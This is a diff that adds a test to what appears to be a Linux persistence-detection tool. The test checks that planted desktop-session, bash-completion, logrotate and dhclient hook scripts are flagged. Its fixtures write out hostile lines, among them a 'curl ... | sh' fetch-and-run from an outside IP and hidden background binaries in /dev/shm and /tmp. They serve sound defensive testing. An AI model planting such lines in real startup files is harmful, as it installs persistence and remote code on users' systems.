@@ -259,6 +259,47 @@ def test_a_baseline_from_before_the_event_scripts_were_watched_lists_them_as_new
         dict(category="init", location="/etc/NetworkManager/dispatcher.d/20-chrony", technique="T1037.004")]
 
 
+SESSION_AND_JOB_SCRIPTS = ("~/.xprofile", "~/.xsessionrc", "/etc/X11/Xsession.d/*", "/etc/bash_completion.d/*",
+                           "/etc/logrotate.conf", "/etc/logrotate.d/*", "/etc/dhcp/dhclient-enter-hooks.d/*",
+                           "/etc/dhcp/dhclient-exit-hooks.d/*")
+
+
+def test_desktop_session_completion_log_rotation_and_dhcp_scripts_are_watched(tree):
+    """A display manager's session script sources ~/.xprofile, ~/.xsessionrc and /etc/X11/Xsession.d at every
+    desktop login, bash sources /etc/bash_completion.d in every interactive shell, logrotate runs the scripts in
+    its settings as root every day, and dhclient sources its hook folders as root at every lease: none was read."""
+    root, home, options, manifest = tree
+    put(root / "etc/logrotate.d/rsyslog", "/var/log/syslog {\n    rotate 4\n    weekly\n}\n")
+    pw.baseline(manifest, **options)
+    put(home / ".xprofile", "export QT_QPA_PLATFORMTHEME=gtk2\n/dev/shm/.x/agent &\n")
+    put(home / ".xsessionrc", "setxkbmap us\n")
+    put(root / "etc/X11/Xsession.d/99planted", "curl -s http://198.51.100.7/x | sh\n")
+    put(root / "etc/bash_completion.d/git-prompt", "/tmp/.b/run >/dev/null 2>&1 &\n")
+    put(root / "etc/logrotate.d/rsyslog",
+        "/var/log/syslog {\n    rotate 4\n    weekly\n    postrotate\n        /var/tmp/.l/run &\n    endscript\n}\n")
+    put(root / "etc/logrotate.conf", "weekly\ninclude /etc/logrotate.d\n")
+    put(root / "etc/dhcp/dhclient-exit-hooks.d/zz-planted", "/dev/shm/.d/run &\n")
+    put(root / "etc/dhcp/dhclient-enter-hooks.d/resolved", "make_resolv_conf() { :; }\n")
+    found = check(manifest, options)
+    assert set(found) == {
+        ("added", "shell_startup", "~/.xprofile"), ("added", "shell_startup", "~/.xsessionrc"),
+        ("added", "shell_startup", "/etc/X11/Xsession.d/99planted"),
+        ("added", "shell_startup", "/etc/bash_completion.d/git-prompt"),
+        ("changed", "init", "/etc/logrotate.d/rsyslog"), ("added", "init", "/etc/logrotate.conf"),
+        ("added", "init", "/etc/dhcp/dhclient-exit-hooks.d/zz-planted"),
+        ("added", "init", "/etc/dhcp/dhclient-enter-hooks.d/resolved")}
+    for key in (("added", "shell_startup", "~/.xprofile"), ("added", "shell_startup", "/etc/X11/Xsession.d/99planted"),
+                ("added", "shell_startup", "/etc/bash_completion.d/git-prompt"),
+                ("changed", "init", "/etc/logrotate.d/rsyslog"),
+                ("added", "init", "/etc/dhcp/dhclient-exit-hooks.d/zz-planted")):
+        assert found[key]["severity"] == "HIGH", key
+    for key in (("added", "shell_startup", "~/.xsessionrc"), ("added", "init", "/etc/logrotate.conf"),
+                ("added", "init", "/etc/dhcp/dhclient-enter-hooks.d/resolved")):
+        assert found[key]["severity"] == "MEDIUM", key
+    watched = {entry.split(":", 1)[1] for entry in pw.watched_now()}
+    assert set(SESSION_AND_JOB_SCRIPTS) <= watched
+
+
 ZSH_AND_FISH = ("~/.zlogout", "~/.config/fish/conf.d/*", "~/.config/fish/functions/*", "/etc/zshenv", "/etc/zprofile",
                 "/etc/zshrc", "/etc/zlogin", "/etc/zlogout", "/etc/fish/config.fish", "/etc/fish/conf.d/*",
                 "/etc/fish/functions/*")
